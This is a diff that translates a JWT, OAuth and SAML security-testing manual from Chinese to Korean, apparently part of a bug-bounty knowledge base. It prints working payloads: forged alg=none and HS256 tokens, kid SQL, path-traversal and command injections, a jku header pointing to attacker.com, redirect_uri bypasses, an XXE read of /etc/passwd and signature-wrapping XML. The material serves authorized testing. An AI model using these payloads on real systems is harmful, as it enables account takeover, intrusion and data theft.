@@ -1,178 +1,178 @@
-> 结构：上半原有是主线（JWT / OAuth / SAML）；下半补充按 api-auth / jwt-oauth / oidc / saml 加深。标题搜即可。
+> 구조: 상반부의 기존 내용은 메인 라인(JWT / OAuth / SAML)이고, 하반부 보충은 api-auth / jwt-oauth / oidc / saml에 따라 심화한다. 제목으로 검색하면 된다.
 >
-> 跨域读 token：SRC 不挖 CORS，**勿开** `cors-test.md`。有跨站写走 `csrf-test.md`，有越权读走 `idor-test.md`。
+> 교차 출처 토큰 읽기: SRC에서는 CORS를 다루지 않으므로 `cors-test.md`를 **열지 말 것**. 교차 사이트 쓰기가 있으면 `csrf-test.md`로, 권한 초과 읽기가 있으면 `idor-test.md`로 간다.
 
-## 一、原有知识库
+## 1. 기존 지식 베이스
 
-# OAuth/JWT/SAML 安全测试手册
+# OAuth/JWT/SAML 보안 테스트 매뉴얼
 
-## 一、JWT 测试
+## 1. JWT 테스트
 
-### 1.1 算法混淆攻击
+### 1.1 알고리즘 혼동 공격
 
 ```python
 import jwt
 import base64
 
-# 原始 JWT
+# 원본 JWT
 token = "eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VyIjoiYWRtaW4ifQ.signature"
 
-# 攻击 1: alg=none（去除签名）
+# 공격 1: alg=none(서명 제거)
 header = {"alg": "none", "typ": "JWT"}
 payload = {"user": "admin"}
 fake_token = base64.urlsafe_b64encode(json.dumps(header).encode()).decode().rstrip('=') + '.' + \
              base64.urlsafe_b64encode(json.dumps(payload).encode()).decode().rstrip('=') + '.'
 
-# 攻击 2: RS256 → HS256（用公钥作为 HMAC 密钥）
-# 1. 获取公钥（从 /jwks.json 或证书）
-# 2. 用公钥作为 HS256 的密钥签名
+# 공격 2: RS256 → HS256(공개 키를 HMAC 키로 사용)
+# 1. 공개 키 가져오기(/jwks.json 또는 인증서에서)
+# 2. 공개 키를 HS256 키로 사용하여 서명
 public_key = open('public.pem', 'rb').read()
 fake_token = jwt.encode({"user": "admin"}, public_key, algorithm='HS256')
 ```
 
-### 1.2 密钥爆破
+### 1.2 키 브루트포스
 
 ```bash
-# jwt_tool 爆破
+# jwt_tool 브루트포스
 python3 jwt_tool.py <JWT> -C -d wordlist.txt
 
-# hashcat 爆破
+# hashcat 브루트포스
 hashcat -a 0 -m 16500 jwt.txt wordlist.txt
 
 # John the Ripper
 john --wordlist=wordlist.txt --format=HMAC-SHA256 jwt.txt
 ```
 
-### 1.3 kid 注入
+### 1.3 kid 인젝션
 
 ```python
-# kid (Key ID) 参数可能存在注入
-# SQL 注入
+# kid (Key ID) 파라미터에 인젝션 가능성 있음
+# SQL 인젝션
 header = {
     "alg": "HS256",
     "kid": "1' UNION SELECT 'secret'--"
 }
 
-# 路径遍历
+# 경로 탐색
 header = {
     "alg": "HS256",
-    "kid": "../../../../../../dev/null"  # 空文件作为密钥
+    "kid": "../../../../../../dev/null"  # 빈 파일을 키로 사용
 }
 
-# 命令注入
+# 명령어 인젝션
 header = {
     "alg": "HS256",
     "kid": "key.txt; whoami"
 }
 ```
 
-### 1.4 jku/x5u 头部篡改
+### 1.4 jku/x5u 헤더 변조
 
 ```python
-# jku: JWK Set URL（指向攻击者服务器）
+# jku: JWK Set URL (공격자 서버를 가리킴)
 header = {
     "alg": "RS256",
     "jku": "https://attacker.com/jwks.json",
     "kid": "attacker-key"
 }
 
-# 攻击者服务器上的 jwks.json
+# 공격자 서버의 jwks.json
 {
   "keys": [
     {
       "kty": "RSA",
       "kid": "attacker-key",
       "use": "sig",
-      "n": "...",  # 攻击者的公钥
+      "n": "...",  # 공격자의 공개 키
       "e": "AQAB"
     }
   ]
 }
 
-# 用攻击者私钥签名 JWT
+# 공격자의 개인 키로 JWT 서명
 ```
 
-### 1.5 exp 过期时间篡改
+### 1.5 exp 만료 시간 변조
 
 ```python
 import jwt
 import time
 
-# 修改 exp 为未来时间
+# exp를 미래 시간으로 변경
 payload = {
     "user": "admin",
-    "exp": int(time.time()) + 86400 * 365  # 1年后过期
+    "exp": int(time.time()) + 86400 * 365  # 1년 후 만료
 }
 
-# 如果服务端不验证签名，直接修改 payload
+# 서버가 서명을 검증하지 않으면 payload를 직접 수정
 ```
 
-### 1.6 签名剥离
+### 1.6 서명 제거
 
 ```bash
-# 去除签名部分，只保留 header.payload.
-# 部分实现可能不检查签名是否存在
+# 서명 부분을 제거하고 header.payload.만 유지
+# 일부 구현은 서명 존재 여부를 확인하지 않을 수 있음
 
-# 原始: eyJhbGci...header.eyJ1c2Vy...payload.c2lnbmF0dXJl...signature
-# 修改: eyJhbGci...header.eyJ1c2Vy...payload.
+# 원본: eyJhbGci...header.eyJ1c2Vy...payload.c2lnbmF0dXJl...signature
+# 수정: eyJhbGci...header.eyJ1c2Vy...payload.
 ```
 
 ---
 
-## 二、OAuth 2.0 测试
+## 2. OAuth 2.0 테스트
 
-### 2.1 redirect_uri 绕过
+### 2.1 redirect_uri 우회
 
 ```bash
-# 原始授权 URL
+# 원본 인증 URL
 https://oauth.target.com/authorize?
   client_id=CLIENT_ID&
   redirect_uri=https://target.com/callback&
   response_type=code&
   scope=read
 
-# 绕过方法 1: 子目录
+# 우회 방법 1: 하위 디렉터리
 redirect_uri=https://target.com/callback/../../attacker.com
 
-# 绕过方法 2: 子域名
+# 우회 방법 2: 하위 도메인
 redirect_uri=https://attacker.target.com/callback
 
-# 绕过方法 3: 参数污染
+# 우회 방법 3: 매개변수 오염
 redirect_uri=https://target.com/callback?next=https://attacker.com
 
-# 绕过方法 4: 开放重定向链
+# 우회 방법 4: 오픈 리다이렉트 체인
 redirect_uri=https://target.com/redirect?url=https://attacker.com
 
-# 绕过方法 5: 域名混淆
+# 우회 방법 5: 도메인 혼동
 redirect_uri=https://target.com.attacker.com
 redirect_uri=https://target.com@attacker.com
 redirect_uri=https://target.com%2eattacker.com
 
-# 绕过方法 6: 协议混淆
+# 우회 방법 6: 프로토콜 혼동
 redirect_uri=javascript:alert(document.domain)
 redirect_uri=data:text/html,<script>alert(1)</script>
 ```
 
-### 2.2 state 参数测试
+### 2.2 state 매개변수 테스트
 
 ```bash
-# 测试 1: state 参数缺失
-# 去掉 state 参数，观察是否仍能完成授权 → CSRF 风险
+# 테스트 1: state 파라미터 누락
+# state 파라미터를 제거하고 인가가 여전히 완료되는지 관찰 → CSRF 위험
 
-# 测试 2: state 可预测
-# 多次授权，观察 state 是否有规律（递增、时间戳等）
+# 테스트 2: state 예측 가능
+# 여러 번 인가하고 state에 규칙성(증가, 타임스탬프 등)이 있는지 관찰
 
-# 测试 3: state 重放
-# 使用已用过的 state 再次授权
+# 테스트 3: state 재전송
+# 이미 사용된 state로 다시 인가
 ```
 
-### 2.3 授权码重放
+### 2.3 인가 코드 재전송
 
 ```bash
-# 1. 完成一次授权，获取 code
-# 2. 用 code 换取 access_token
-# 3. 再次用同一 code 换取 token
-# 如果成功 → 授权码可重放
+# 1. 인가를 한 번 완료한 후 code 획득
+# 2. code로 access_token 교환
+# 3. 동일한 code로 다시 token 교환
+# 성공하면 → 인가 코드 재사용 가능
 
 curl -X POST "https://oauth.target.com/token" \
   -d "grant_type=authorization_code" \
@@ -182,11 +182,11 @@ curl -X POST "https://oauth.target.com/token" \
   -d "redirect_uri=https://target.com/callback"
 ```
 
-### 2.4 scope 提升
+### 2.4 scope 권한 상승
 
 ```bash
-# 请求时 scope=read
-# 授权后修改 code 换 token 时的 scope
+# 요청 시 scope=read
+# 인가 후 code를 변경해 token 교환 시 scope
 
 curl -X POST "https://oauth.target.com/token" \
   -d "grant_type=authorization_code" \
@@ -194,59 +194,59 @@ curl -X POST "https://oauth.target.com/token" \
   -d "client_id=CLIENT_ID" \
   -d "client_secret=CLIENT_SECRET" \
   -d "redirect_uri=https://target.com/callback" \
-  -d "scope=read write admin"  # 提升权限
+  -d "scope=read write admin"  # 권한 상승
 ```
 
-### 2.5 隐式授权流 token 泄露
+### 2.5 암시적 인가 흐름 토큰 누출
 
 ```bash
-# Implicit Flow 直接在 URL fragment 返回 token
+# Implicit Flow는 URL fragment로 token을 직접 반환
 https://target.com/callback#access_token=TOKEN&token_type=Bearer
 
-# 风险:
-# 1. Referer 泄露（访问外部链接时）
-# 2. 浏览器历史记录
-# 3. 日志记录
+# 위험:
+# 1. Referer 유출(외부 링크 접속 시)
+# 2. 브라우저 기록
+# 3. 로그 기록
 
-# 测试: 在回调页面插入外部资源
+# 테스트: 콜백 페이지에 외부 리소스 삽입
 <img src="https://attacker.com/log">
-# 检查 attacker.com 日志是否收到 Referer 含 token
+# attacker.com 로그에 token이 포함된 Referer가 수신되는지 확인
 ```
 
-### 2.6 PKCE 缺失测试
+### 2.6 PKCE 누락 테스트
 
 ```bash
-# PKCE (Proof Key for Code Exchange) 用于防止授权码拦截
+# PKCE (Proof Key for Code Exchange)는 인가 코드 가로채기를 방지하는 데 사용됨
 
-# 测试: 不发送 code_challenge 和 code_verifier
-# 1. 授权时不带 code_challenge
-# 2. 换 token 时不带 code_verifier
-# 如果仍能成功 → 未强制 PKCE
+# 테스트: code_challenge 및 code_verifier 전송 안 함
+# 1. 인가 시 code_challenge 없이
+# 2. token 교환 시 code_verifier 없이
+# 여전히 성공하면 → PKCE가 강제되지 않음
 ```
 
-### 2.7 client_secret 泄露
+### 2.7 client_secret 누출
 
 ```bash
-# 检查 JS 源码
+# JS 소스 확인
 grep -r "client_secret" *.js
 grep -r "clientSecret" *.js
 
-# 检查移动端 APK
+# 모바일 APK 확인
 apktool d app.apk
 grep -r "client_secret" app/
 
-# 检查 Git 历史
+# Git 이력 확인
 git log -p | grep -i "client_secret"
 ```
 
 ---
 
-## 三、SAML 测试
+## 3. SAML 테스트
 
-### 3.1 签名绕过（XML 签名包装攻击）
+### 3.1 서명 우회(XML 서명 래핑 공격)
 
 ```xml
-<!-- 原始 SAML Response -->
+<!-- 원본 SAML Response -->
 <samlp:Response>
   <Assertion ID="original">
     <Subject>
@@ -256,7 +256,7 @@ git log -p | grep -i "client_secret"
   </Assertion>
 </samlp:Response>
 
-<!-- 攻击: 插入恶意 Assertion -->
+<!-- 공격: 악성 Assertion 삽입 -->
 <samlp:Response>
   <Assertion ID="evil">
     <Subject>
@@ -271,28 +271,28 @@ git log -p | grep -i "client_secret"
   </Assertion>
 </samlp:Response>
 
-<!-- 如果应用读取第一个 Assertion 但验证第二个签名 → 绕过 -->
+<!-- 앱이 첫 번째 Assertion을 읽지만 두 번째 서명을 검증하면 → 우회 -->
 ```
 
-### 3.2 断言篡改
+### 3.2 어서션 변조
 
 ```xml
-<!-- 修改 NameID -->
+<!-- NameID 수정 -->
 <NameID>admin@example.com</NameID>
 
-<!-- 修改属性 -->
+<!-- 속성 수정 -->
 <Attribute Name="role">
   <AttributeValue>admin</AttributeValue>
 </Attribute>
 
-<!-- 修改过期时间 -->
+<!-- 만료 시간 수정 -->
 <Conditions NotBefore="2020-01-01" NotOnOrAfter="2030-01-01">
 ```
 
-### 3.3 XXE 注入
+### 3.3 XXE 주입
 
 ```xml
-<!-- SAML 请求中注入 XXE -->
+<!-- SAML 요청에 XXE 주입 -->
 <?xml version="1.0"?>
 <!DOCTYPE foo [
   <!ENTITY xxe SYSTEM "file:///etc/passwd">
@@ -302,37 +302,37 @@ git log -p | grep -i "client_secret"
 </samlp:AuthnRequest>
 ```
 
-### 3.4 注释注入截断
+### 3.4 주석 주입 절단
 
 ```xml
-<!-- 利用 XML 注释截断签名验证 -->
+<!-- XML 주석을 이용한 서명 검증 절단 -->
 <NameID>victim@example.com<!--</NameID>
 <NameID>attacker@example.com</NameID>-->
 ```
 
 ---
 
-## 四、测试工具
+## 4. 테스트 도구
 
 ### jwt_tool
 
 ```bash
-# 安装
+# 설치
 git clone https://github.com/ticarpi/jwt_tool
 cd jwt_tool
 python3 jwt_tool.py -h
 
-# 扫描所有漏洞
+# 모든 취약점 스캔
 python3 jwt_tool.py <JWT> -M at
 
-# 爆破密钥
+# 키 브루트포스
 python3 jwt_tool.py <JWT> -C -d wordlist.txt
 
-# 篡改 payload
+# payload 변조
 python3 jwt_tool.py <JWT> -T
 ```
 
-### Burp 插件
+### Burp 플러그인
 
 ```
 - JSON Web Tokens (JWT4B)
@@ -340,22 +340,22 @@ python3 jwt_tool.py <JWT> -T
 - OAuth Scanner
 ```
 
-### Python 脚本示例
+### Python 스크립트 예시
 
 ```python
 import requests
 import jwt
 
-# JWT 测试
+# JWT 테스트
 def test_jwt_none_alg(token):
-    """测试 alg=none 攻击"""
+    """alg=none 공격 테스트"""
     header, payload, sig = token.split('.')
     
-    # 解码 payload
+    # payload 디코딩
     import base64, json
     payload_data = json.loads(base64.urlsafe_b64decode(payload + '=='))
     
-    # 构造 alg=none token
+    # alg=none token 생성
     new_header = base64.urlsafe_b64encode(
         json.dumps({"alg": "none", "typ": "JWT"}).encode()
     ).decode().rstrip('=')
@@ -365,26 +365,26 @@ def test_jwt_none_alg(token):
     
     fake_token = f"{new_header}.{new_payload}."
     
-    # 测试
+    # 테스트
     r = requests.get("https://target.com/api/me",
                      headers={"Authorization": f"Bearer {fake_token}"})
     return r.status_code == 200
 
-# OAuth redirect_uri 测试
+# OAuth redirect_uri 테스트
 def test_redirect_uri_bypass(auth_url, payloads):
-    """测试 redirect_uri 绕过"""
+    """redirect_uri 우회 테스트"""
     for payload in payloads:
         test_url = auth_url.replace(
             "redirect_uri=https://target.com/callback",
             f"redirect_uri={payload}"
         )
-        print(f"测试: {payload}")
-        # 手动访问 test_url 观察是否跳转到攻击者域名
+        print(f"테스트: {payload}")
+        # test_url을 수동으로 방문하여 공격자 도메인으로 리디렉션되는지 확인
 ```
 
 ---
 
-## 二、补充：api-auth-and-jwt-abuse
+## 2. 보충: api-auth-and-jwt-abuse
 
 ### api-auth-and-jwt-abuse
 
@@ -451,15 +451,15 @@ Path case / slash variants
 
 ## 5. NEXT ROUTING
 
-- For GraphQL batching and hidden parameters: [graphql and hidden parameters](graphql-test.md)
-- For default credential and brute-force planning: [authentication bypass](authbypass-test.md)
-- For full JWT and OAuth depth: [jwt oauth token attacks](oauth-jwt-test.md)
-- For OAuth or OIDC configuration flaws in browser and SSO flows: [oauth oidc misconfiguration](oauth-jwt-test.md)
-- 跨域读 token：SRC 不挖 CORS，**勿开** `cors-test.md`。有跨站写走 `csrf-test.md`，有越权读走 `idor-test.md`
+- GraphQL 배칭 및 숨겨진 파라미터는: [graphql and hidden parameters](graphql-test.md)
+- 기본 자격 증명 및 브루트포스 계획은: [authentication bypass](authbypass-test.md)
+- JWT 및 OAuth 전체 깊이는: [jwt oauth token attacks](oauth-jwt-test.md)
+- 브라우저 및 SSO 흐름의 OAuth 또는 OIDC 구성 결함은: [oauth oidc misconfiguration](oauth-jwt-test.md)
+- 교차 출처 토큰 읽기: SRC에서는 CORS를 파지 않으므로 `cors-test.md`를 **열지 마세요**. 교차 사이트 쓰기가 있으면 `csrf-test.md`로, 권한 초월 읽기가 있으면 `idor-test.md`로 가세요
 
 ---
 
-## 补充：jwt-oauth-token-attacks
+## 보충: jwt-oauth-token-attacks
 
 ### jwt-oauth-token-attacks
 
@@ -727,7 +727,7 @@ CDN logs
 □ If HS256: brute force with hashcat/rockyou
 □ Check kid parameter → try SQL injection + path traversal
 □ Check jku/x5u header → redirect to attacker JWKS
-□ 用户给的会话禁止调 logout，不测「退出后会话还在」。自己注册/匿名建的测试号可以测退出后票是否失效
+□ 사용자가 제공한 세션에서는 logout 호출 금지, 「로그아웃 후 세션 유지」 테스트하지 않음. 직접 등록/익명으로 만든 테스트 계정은 로그아웃 후 티켓 무효화 여부 테스트 가능
 □ Test expired token acceptance (exp claim)
 □ Check for token in GET params (log leakage) vs header
 ```
@@ -750,7 +750,7 @@ CDN logs
 
 ---
 
-## 补充：oauth-oidc-misconfiguration
+## 보충: oauth-oidc-misconfiguration
 
 ### oauth-oidc-misconfiguration
 
@@ -782,20 +782,20 @@ For token cryptography and JWT header abuse, also load:
 
 ## 3. QUICK TRIAGE
 
-1. Map the full flow: authorize, callback, token exchange。用户给的会话不要测登出。
-2. Replay callback flows with altered `state`, `nonce`, and `redirect_uri`.
-3. Compare SPA, mobile, and web clients for weaker validation.
-4. Check whether one provider account can be rebound to another local account.
+1. 전체 흐름을 매핑하세요: authorize, callback, token exchange. 사용자가 제공한 세션에서는 로그아웃을 테스트하지 마세요.
+2. 변경된 `state`, `nonce`, `redirect_uri`로 콜백 흐름을 재생하세요.
+3. SPA, 모바일, 웹 클라이언트를 비교하여 더 약한 검증을 찾으세요.
+4. 하나의 provider 계정을 다른 로컬 계정에 다시 바인딩할 수 있는지 확인하세요.
 
 ## 4. RELATED ROUTES
 
-- 跨域读 token：SRC 不挖 CORS，**勿开** `cors-test.md`。有跨站写走 `csrf-test.md`，有越权读走 `idor-test.md`
-- XML federation or enterprise SSO: [saml sso assertion attacks](oauth-jwt-test.md)
-- CSRF-heavy login or binding bugs: [csrf cross site request forgery](csrf-test.md)
+- 교차 출처 token 읽기: SRC는 CORS를 파지 않으므로 **열지 말 것** `cors-test.md`. 교차 사이트 쓰기가 있으면 `csrf-test.md`로, 권한 초과 읽기가 있으면 `idor-test.md`로
+- XML federation 또는 enterprise SSO: [saml sso assertion attacks](oauth-jwt-test.md)
+- CSRF가 많은 로그인 또는 바인딩 버그: [csrf cross site request forgery](csrf-test.md)
 
 ---
 
-## 补充：saml-sso-assertion-attacks
+## 보충: saml-sso-assertion-attacks
 
 ### saml-sso-assertion-attacks
 
